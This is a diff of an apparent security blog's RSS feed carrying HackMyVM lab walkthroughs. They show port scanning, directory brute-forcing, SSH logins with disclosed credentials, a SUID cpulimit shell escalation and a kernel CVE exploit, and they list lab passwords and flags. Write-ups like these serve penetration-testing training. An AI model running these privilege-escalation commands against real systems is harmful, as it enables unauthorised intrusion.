+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>curl -s http://10.10.10.6:8888/rootDesc.xml
+</span></span></code></pre></div><p>The response contained what appeared to be valid credentials:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>upnp:nat123!
+</span></span></code></pre></div><p><img alt="UPnP Credentials" loading="lazy" src="/images/hmv/rooted/upnp_creds.png"></p>
+<p>Since SSH was exposed on port <code>22</code>, I tested these credentials against the SSH service.</p>
+<hr>
+<h2 id="initial-access">Initial Access</h2>
+<p>The credentials were valid for the <code>upnp</code> user.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Username: upnp
+</span></span><span style="display:flex;"><span>Password: nat123!
+</span></span></code></pre></div><p>I connected to the machine using SSH:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ssh upnp@10.10.10.6
+</span></span></code></pre></div><p><img alt="SSH Login" loading="lazy" src="/images/hmv/rooted/ssh_upnp.png"></p>
+<p>After obtaining a shell, I first checked the user&rsquo;s sudo permissions.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p>The <code>upnp</code> user did not have any useful sudo permissions.</p>
+<p><img alt="No Sudo Permissions" loading="lazy" src="/images/hmv/rooted/no_sudo.png"></p>
+<p>Since sudo was not an option, I continued looking for other privilege-escalation opportunities.</p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="suid-enumeration">SUID Enumeration</h3>
+<p>I searched the filesystem for SUID binaries:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>find / -perm -4000 -type f 2&gt;/dev/null
+</span></span></code></pre></div><p>A <code>cpulimit</code> binary with the SUID bit set was found.</p>
+<p><img alt="SUID Files" loading="lazy" src="/images/hmv/rooted/find_suid.png"></p>
+<p>A SUID binary runs with the privileges of its owner. Since <code>cpulimit</code> was running with elevated privileges, I investigated whether it could be abused to execute another program with those privileges.</p>
+<hr>
+<h3 id="cpulimit">cpulimit</h3>
+<p>I checked the available options:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cpulimit --help
+</span></span></code></pre></div><p><img alt="cpulimit Help" loading="lazy" src="/images/hmv/rooted/cpulimit_help.png"></p>
+<p>The <code>-f</code> option allows the specified program to run in the foreground, while <code>-l</code> specifies the CPU usage limit.</p>
+<p>A CPU limit needs to be supplied. Without one, attempting to launch a shell can cause the process to exit immediately.</p>
+<p>GTFOBins documents a similar technique:</p>
+<ul>
+<li><a href="https://gtfobins.org/gtfobins/cpulimit/">https://gtfobins.org/gtfobins/cpulimit/</a></li>
+</ul>
+<p>I used:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cpulimit -l <span style="color:#ae81ff">100</span> -f -- /bin/sh -p
+</span></span></code></pre></div><p>The command spawned a privileged shell.</p>
+<p><img alt="Root Shell" loading="lazy" src="/images/hmv/rooted/root.png"></p>
+<p>I verified the privileges:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>id
+</span></span></code></pre></div><p>The shell was running as <code>root</code>, completing the privilege escalation.</p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>upnp:nat123!
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:70f631df929ad442dee6a7b461e3b628ad7856c6c56c63b416c4396c93ac6c96
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>root:37149263831ce0ea0278305dcb04b680e7b0fcff6133cf2ec8af49b235ea41ba
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
     <item>
       <title>Longshao - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hmv/longshao/</link>
       <pubDate>Thu, 30 Jul 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hmv/longshao/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.33.146.142&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP:&lt;/strong&gt; &lt;code&gt;10.33.146.133&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, identify exposed services, gain initial SSH access using disclosed credentials, and escalate privileges by exploiting &lt;strong&gt;CVE-2026-46331&lt;/strong&gt; affecting the Alpine Linux kernel.&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://nvru.github.io/images/hmv/longshao/vm.png&#34; alt=&#34;Machine information&#34;&gt;&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h2&gt;
-&lt;h3 id=&#34;rustscan&#34;&gt;RustScan&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.33.146.133 -- -sC -sV -A -oN nmap/rust
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;results&#34;&gt;Results&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT   STATE SERVICE REASON  VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp open  ssh     syn-ack OpenSSH 10.3 (protocol 2.0)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp open  http    syn-ack Apache httpd 2.4.67 ((Unix))
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_http-server-header: Apache/2.4.67 (Unix)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| http-methods:
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_  Supported Methods: GET HEAD POST OPTIONS
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_http-title: Maze 内部管理系统 - 登录
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;Only two services were exposed:&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the Longshao machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Attacker IP:</strong> <code>10.33.146.142</code></li>
+<li><strong>Target Machine IP:</strong> <code>10.33.146.133</code></li>
+</ul>
+<p>The objective was to enumerate the target, identify exposed services, gain initial SSH access using disclosed credentials, and escalate privileges by exploiting <strong>CVE-2026-46331</strong> affecting the Alpine Linux kernel.</p>
+<p><img alt="Machine information" loading="lazy" src="/images/hmv/longshao/vm.png"></p>
+<hr>
+<h2 id="port-scanning">Port Scanning</h2>
+<h3 id="rustscan">RustScan</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.33.146.133 -- -sC -sV -A -oN nmap/rust
+</span></span></code></pre></div><h3 id="results">Results</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT   STATE SERVICE REASON  VERSION
+</span></span><span style="display:flex;"><span>22/tcp open  ssh     syn-ack OpenSSH 10.3 (protocol 2.0)
+</span></span><span style="display:flex;"><span>80/tcp open  http    syn-ack Apache httpd 2.4.67 ((Unix))
+</span></span><span style="display:flex;"><span>|_http-server-header: Apache/2.4.67 (Unix)
+</span></span><span style="display:flex;"><span>| http-methods:
+</span></span><span style="display:flex;"><span>|_  Supported Methods: GET HEAD POST OPTIONS
+</span></span><span style="display:flex;"><span>|_http-title: Maze 内部管理系统 - 登录
+</span></span></code></pre></div><p>Only two services were exposed:</p>
+<ul>
+<li><strong>SSH</strong> on port <strong>22</strong></li>
+<li><strong>Apache HTTP Server</strong> on port <strong>80</strong></li>
+</ul>
+<p>The web application became the primary focus for further enumeration.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="web-application">Web Application</h3>
+<p>Browsing to the web server presented a simple login page.</p>
+<p><img alt="Login page" loading="lazy" src="/images/hmv/longshao/http.png"></p>
+<p>Inspecting the page source did not reveal anything useful, and there were no hidden comments or JavaScript files of interest.</p>
+<p>The <code>robots.txt</code> file also did not contain any interesting entries.</p>
+<p><img alt="robots.txt" loading="lazy" src="/images/hmv/longshao/robots.png"></p>
+<p>Using the Wappalyzer browser extension showed the application was powered by <strong>PHP 8.2.31</strong> running behind Apache.</p>
+<p><img alt="Wappalyzer" loading="lazy" src="/images/hmv/longshao/wapp.png"></p>
+<p>After searching for publicly known vulnerabilities affecting this PHP version, nothing useful was found.</p>
+<hr>
+<h3 id="directory-enumeration">Directory Enumeration</h3>
+<p>Since the login page did not provide an obvious attack surface, I performed directory brute-forcing.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>gobuster dir <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>-u http://10.33.146.133/ <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>-w /opt/wordlists/seclists/Discovery/Web-Content/DirBuster-2007_directory-list-2.3-big.txt <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>-x php,html,js,xml,db,sql,txt,png
+</span></span></code></pre></div><p>A hidden page was discovered:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/dashboard.php
+</span></span></code></pre></div><p><img alt="Directory enumeration" loading="lazy" src="/images/hmv/longshao/dir_brute.png"></p>
+<p>Visiting the page displayed a warning message intended for administrators. More importantly, it accidentally disclosed SSH credentials.</p>
+<p><img alt="Dashboard" loading="lazy" src="/images/hmv/longshao/dashboard.png"></p>
+<hr>
+<h3 id="information-disclosure">Information Disclosure</h3>
+<p>The exposed page contained valid SSH credentials:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Username: baolong
+</span></span><span style="display:flex;"><span>Password: jinhua
+</span></span></code></pre></div><p>This information disclosure provided direct access to the target system.</p>
+<hr>
+<h2 id="initial-access">Initial Access</h2>
+<p>Using the recovered credentials, SSH authentication succeeded immediately.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Username: baolong
+</span></span><span style="display:flex;"><span>Password: jinhua
+</span></span></code></pre></div><p><img alt="SSH Login" loading="lazy" src="/images/hmv/longshao/ssh_baolong.png"></p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="baolong--baolong">baolong → baolong</h3>
+<p>The first step after obtaining a shell was checking for common privilege escalation vectors.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p>The user had no useful sudo permissions.</p>
+<p><img alt="sudo" loading="lazy" src="/images/hmv/longshao/sudo.png"></p>
+<p>I also checked the user&rsquo;s groups and searched the <code>/home</code> directory for other user accounts.</p>
+<p>Although multiple home directories existed, they were empty.</p>
+<p><img alt="Home directories" loading="lazy" src="/images/hmv/longshao/home.png"></p>
+<p>To verify whether those users actually existed, I checked <code>/etc/passwd</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cat /etc/passwd | grep sh$
+</span></span></code></pre></div><p><img alt="User enumeration" loading="lazy" src="/images/hmv/longshao/check_users.png"></p>
+<p>Nothing useful was obtained from user enumeration.</p>
+<hr>
+<h3 id="interesting-files">Interesting Files</h3>
+<p>While enumerating the filesystem, I noticed two unusual files located in the root directory.</p>
+<p><img alt="Interesting files" loading="lazy" src="/images/hmv/longshao/two_files.png"></p>
+<p>One of them was an extremely large file that could be read by the current user.</p>
+<p>Because of its size, I copied it to my attacking machine for offline analysis instead of processing it locally.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>scp baolong@10.33.146.133:/empty .
+</span></span></code></pre></div><p><img alt="Large file" loading="lazy" src="/images/hmv/longshao/huge.png"></p>
+<p>Although these files were interesting, they ultimately were not required for privilege escalation.</p>
+<hr>
+<h3 id="kernel-vulnerability-cve-2026-46331">Kernel Vulnerability (CVE-2026-46331)</h3>
+<p>Checking the operating system version revealed the machine was running Alpine Linux with kernel version <strong>7.0.10</strong>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>uname -a
+</span></span></code></pre></div><p><img alt="Kernel version" loading="lazy" src="/images/hmv/longshao/uname.png"></p>
+<p>Searching for public exploits targeting this kernel version led to <strong>CVE-2026-46331</strong>.</p>
+<p>Reference:</p>
+<ul>
+<li><a href="https://github.com/yanxinwu946/CVE-2026-46331">https://github.com/yanxinwu946/CVE-2026-46331</a></li>
+</ul>
+<p>The proof-of-concept repository even included examples using the same kernel version.</p>
+<p><img alt="Affected targets" loading="lazy" src="/images/hmv/longshao/cve_targets.png"></p>
+<p>After compiling and executing the exploit, root privileges were obtained successfully.</p>
+<p><img alt="Exploit" loading="lazy" src="/images/hmv/longshao/exploit.png"></p>
+<hr>
+<h3 id="root-access">Root Access</h3>
+<p>After obtaining a root shell, I navigated to the root user&rsquo;s home directory and found a file containing the root password.</p>
+<p><img alt="Password file" loading="lazy" src="/images/hmv/longshao/pass.png"></p>
+<p>Using the recovered password, I authenticated as the root user.</p>
+<p><img alt="Root login" loading="lazy" src="/images/hmv/longshao/su.png"></p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>baolong:jinhua
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>root:chaojiheianwudilong
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:flag{user-3408c2a9ca636da4a40f054eea401fd9}
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>root:flag{root-e0bf0dabcccb7d4519c0ad4b431aff16}
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
   </channel>
 </rss>
